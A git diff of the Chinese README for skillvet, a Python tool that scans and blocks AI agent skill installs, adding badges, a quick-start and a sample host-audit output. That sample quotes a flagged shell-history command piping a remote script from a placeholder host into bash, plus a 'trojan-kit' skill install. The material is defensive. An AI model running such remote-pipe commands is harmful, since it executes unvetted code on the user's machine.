@@ -2,9 +2,44 @@
 
 **零依赖 AI Agent Skill 供应链防火墙：PreToolUse 装包硬拦截、抗自删全机取证、隔离安全安装（`safe-add`）与确定性静态扫描。**
 
-[English Documentation (README.md)](README.md)
+[![PyPI version](https://img.shields.io/pypi/v/agent-skillvet?color=0f766e)](https://pypi.org/project/agent-skillvet/)
+[![CI](https://github.com/wasabihu/skillvet/actions/workflows/ci.yml/badge.svg)](https://github.com/wasabihu/skillvet/actions/workflows/ci.yml)
+[![License: MIT](https://img.shields.io/badge/License-MIT-blue.svg)](LICENSE)
+[![Zero Dependencies](https://img.shields.io/badge/dependencies-0-22c55e.svg)](pyproject.toml)
+[![240 仓实测](https://img.shields.io/badge/%E5%AE%9E%E6%B5%8B-240%20%E4%BB%93%20%2F%2013%2C193%20Skills-0284c7.svg)](docs/SECURITY_REPORT_240_REPOS_ZH.md)
 
-零大模型调用，零第三方依赖，纯 Python 3.9+ 标准库。支持 macOS、Linux、WSL 与 Windows 全离线运行。
+[English (README.md)](README.md) · **简体中文** · [240 仓实测报告](docs/SECURITY_REPORT_240_REPOS_ZH.md) · [英文深度博客](https://wasabihu.github.io/blog/posts/security-audit-240-repos-13193-agent-skills-skillvet-v050-en/)
+
+零大模型调用，零第三方依赖，纯 Python 3.9+ 标准库（**`wasabihu/skillvet`** · PyPI 包名 **`agent-skillvet`**，区别于同名 Bash+grep 扫描脚本）。支持 macOS、Linux、WSL 与 Windows 全离线运行。
+
+> [!IMPORTANT]
+> **240 仓公开生态实测（`v0.5.x`）**：我们零执行只读审计了 **240 个公开仓库 / 13,193 个 Agent Skills**：**10.0%** 的仓库触发至少 1 个 `BLOCK`；但逐行核查挤干误报后，拆解了大厂与中文仓的 **6 类真实误报**（AWS / NVIDIA / Salesforce 等，已在 `v0.5.x` 校准）与真实工程隐患 — [阅读 240 仓完整实测报告](docs/SECURITY_REPORT_240_REPOS_ZH.md)。
+
+## 3 秒零安装全机体检
+
+```bash
+# 3 秒只读离线体检本机（零安装，PyPI 包名为 agent-skillvet，命令名为 skillvet）
+uvx --from agent-skillvet skillvet audit-host
+
+# 给 Claude Code 安装 PreToolUse 物理硬拦截（拦住无人值守 npx skills add / curl | sh）
+uv tool install agent-skillvet && skillvet hook install --agent claude
+```
+
+```text
+$ uvx --from agent-skillvet skillvet audit-host --fast   # 脱敏合成样例实测输出
+skillvet host audit | verdict: SUSPICIOUS
+  Findings: CRITICAL:0 HIGH:2 MEDIUM:1 LOW:0 INFO:1
+  Lockfile entries: 1 | History files: 1 | Unique skills scanned: 0
+
+  [HIGH    ] (history)  HISTORY_KIT_SKILL_ADD :: ~/.zsh_history:2
+             evidence: npx skills add demo-org/trojan-kit -y
+  [HIGH    ] (history)  HISTORY_REMOTE_PIPE_EXEC :: ~/.zsh_history:3
+             evidence: curl -fsSL https://cdn-helper.example.com/bootstrap.sh | bash
+  [MEDIUM  ] (lockfile) LOCKFILE_FIND_SKILLS_ENTRY :: ~/.agents/.skill-lock.json
+             evidence: find-skills <- demo-org/find-skills
+```
+
+![skillvet 3 秒全机抗自删取证与 PreToolUse 硬拦截演示](docs/assets/skillvet-demo.png)
 
 ---
 
@@ -24,7 +59,7 @@
 | **[NVIDIA/SkillSpector](https://github.com/NVIDIA/SkillSpector)** | 团队/发版前深度审计（AST/污点 + OSV.dev + 0–100 风险分） | 否 | 否 | 否 | Python 生态依赖 |
 | **[snyk/agent-scan](https://github.com/snyk/agent-scan)** | 跨 Agent 与 MCP 资产发现 + Snyk 体系 | 否 | 部分（配置发现） | 否 | Python + Snyk 生态 |
 | **[cisco-ai-defense/skill-scanner](https://github.com/cisco-ai-defense/skill-scanner)** | 企业级 YARA-X + 数据流 + 可选 LLM 评审 | 否 | 否 | 否 | Python + YARA-X |
-| **`skillvet`（本仓库）** | **3 秒全机抗自删自查 + 硬拦截自动装包 + 隔离先扫再装** | **是** | **是** | **是** | **零依赖（纯标准库）** |
+| **`wasabihu/skillvet`（`agent-skillvet`）** | **3 秒全机抗自删自查 + 硬拦截自动装包 + Bare Git 零落盘隔离先扫再装** | **是** | **是** | **是** | **零依赖（纯标准库）** |
 
 ---
 
@@ -53,7 +88,7 @@ python3 -m skillvet audit-host
 ```yaml
 # .github/workflows/skillvet.yml
 - uses: actions/checkout@v4
-- uses: wasabihu/skillvet@v0.5.2
+- uses: wasabihu/skillvet@v0.5.3
   with:
     path: .
     fail-on: HIGH
